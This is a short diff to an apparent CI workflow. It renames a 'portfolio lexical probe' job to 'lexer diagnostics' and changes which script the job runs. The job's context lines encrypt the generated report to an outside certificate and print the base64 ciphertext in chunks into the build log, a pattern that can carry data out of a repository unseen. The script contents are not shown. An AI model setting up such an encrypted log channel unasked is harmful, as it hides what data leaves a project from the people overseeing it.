@@ -1,4 +1,4 @@
-name: Temporary public portfolio lexical probe
+name: Temporary public portfolio lexer diagnostics
 on:
   push:
     branches:
@@ -28,7 +28,7 @@ jobs:
         run: |
           set -euo pipefail
           umask 077
-          "$RUNNER_TEMP/portfolio-lexer/bin/python" portfolio_scan.py public-snapshots.json "$RUNNER_TEMP/portfolio-report.json"
+          "$RUNNER_TEMP/portfolio-lexer/bin/python" diagnose_lexers.py public-snapshots.json "$RUNNER_TEMP/portfolio-report.json"
           gzip -n -9 -c "$RUNNER_TEMP/portfolio-report.json" > "$RUNNER_TEMP/portfolio-report.gz"
           openssl cms -encrypt -binary -aes-256-cbc -outform DER -in "$RUNNER_TEMP/portfolio-report.gz" -out "$RUNNER_TEMP/portfolio-report.der" receiver.crt
           python3 -c 'import base64,hashlib,sys; from pathlib import Path; b=Path(sys.argv[1]).read_bytes(); s=base64.b64encode(b).decode(); print("AUDIT_CIPHERTEXT_SHA256="+hashlib.sha256(b).hexdigest()); print("\n".join("AUDIT_CIPHERTEXT:"+s[i:i+100] for i in range(0,len(s),100))); print("AUDIT_CIPHERTEXT_END")' "$RUNNER_TEMP/portfolio-report.der"
